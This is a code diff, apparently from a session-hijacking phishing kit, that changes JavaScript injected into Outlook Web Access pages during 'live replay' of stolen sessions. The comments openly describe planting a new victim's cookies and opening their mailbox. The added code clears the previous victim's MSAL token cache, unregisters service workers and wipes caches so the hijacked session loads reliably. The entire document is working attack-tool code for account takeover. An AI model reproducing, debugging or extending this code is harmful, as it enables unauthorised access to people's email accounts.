@@ -785,22 +785,61 @@ inject_js: |
     }
 
     // --- live replay: drop the previous victim's MSAL token cache --------------
-    // A live hop arrives with `?__keep=<names>` (see export.js). MSAL caches tokens
-    // in localStorage per account, so on a later replay the app silently reuses the
-    // PREVIOUS victim's cached token and opens *their* mailbox even though the
-    // planted cookies are the new victim's. Clear the cache on that first hop so
-    // MSAL re-acquires from the planted cookies. Runs before the app boots.
+    // A live hop arrives with `?__keep=<names>` (see export.js) on a work replay;
+    // a consumer replay reaches the app through the authorize, which keeps no
+    // query, so the per-replay `window.name` nonce marks it instead. MSAL caches
+    // tokens in localStorage per account, so on a later replay the app silently
+    // reuses the PREVIOUS victim's cached token and opens *their* mailbox even
+    // though the planted cookies are the new victim's. Clear the cache on that
+    // first hop so MSAL re-acquires from the planted cookies.
     try {
+      var wn0 = {};
+      try { wn0 = JSON.parse(window.name || '') || {}; } catch (e) { wn0 = {}; }
       // Do NOT re-clear on a self-heal retry (`__retry=1`): the whole point of the
       // retry is to reuse the MSAL cache the first load just built. Clearing it
       // again would make the retry as cold as the first attempt.
-      if (/[?&]__keep=/.test(location.search) && !/[?&]__retry=1/.test(location.search)) {
+      var coldSeen = '';
+      try { coldSeen = sessionStorage.getItem('__sableCold') || ''; } catch (e) { coldSeen = ''; }
+      if ((/[?&]__keep=/.test(location.search) || (wn0.cold && coldSeen !== wn0.cold)) && !/[?&]__retry=1/.test(location.search)) {
         var kill = [];
         for (var ki = 0; ki < localStorage.length; ki++) {
           var kk = localStorage.key(ki);
           if (kk && (kk.indexOf('msal.') === 0 || kk.indexOf('olk-') === 0)) kill.push(kk);
         }
         for (var kj = 0; kj < kill.length; kj++) localStorage.removeItem(kill[kj]);
+      }
+    } catch (e) { /* never break the page */ }
+
+    // --- live replay: cold-start the origin once --------------------------------
+    // The app origin is shared by every replay tab and keeps OWA's service worker
+    // and caches. A second replay while an older replay tab is open boots that
+    // tab's shell, `startupdata` goes out without a valid token and the app
+    // 401-loops on "Something went wrong". The reset page put a per-replay nonce
+    // on `window.name`; unregister the worker, drop its caches, reload ONCE
+    // uncontrolled. The nonce is stored so the reload (and any `__retry=1`
+    // reload) does not loop.
+    try {
+      var wnc = {};
+      try { wnc = JSON.parse(window.name || '') || {}; } catch (e) { wnc = {}; }
+      var cold = String(wnc.cold || '');
+      if (cold && !/[?&]__retry=1/.test(location.search) &&
+        navigator.serviceWorker && navigator.serviceWorker.controller) {
+        var coldDone = '';
+        try { coldDone = sessionStorage.getItem('__sableCold') || ''; } catch (e) { /* */ }
+        if (coldDone !== cold) {
+          try { sessionStorage.setItem('__sableCold', cold); } catch (e) { /* */ }
+          var coldGo = function () { try { location.reload(); } catch (e) { /* */ } };
+          try {
+            navigator.serviceWorker.getRegistrations().then(function (rs) {
+              Promise.all(rs.map(function (r) { try { return r.unregister(); } catch (e) { return null; } })).then(function () {
+                var keys = (window.caches && window.caches.keys) ? window.caches.keys() : Promise.resolve([]);
+                keys.then(function (ks) {
+                  return Promise.all(ks.map(function (k) { try { return caches.delete(k); } catch (e) { return null; } }));
+                }).then(coldGo, coldGo);
+              }, coldGo);
+            }, coldGo);
+          } catch (e) { coldGo(); }
+        }
       }
     } catch (e) { /* never break the page */ }
 
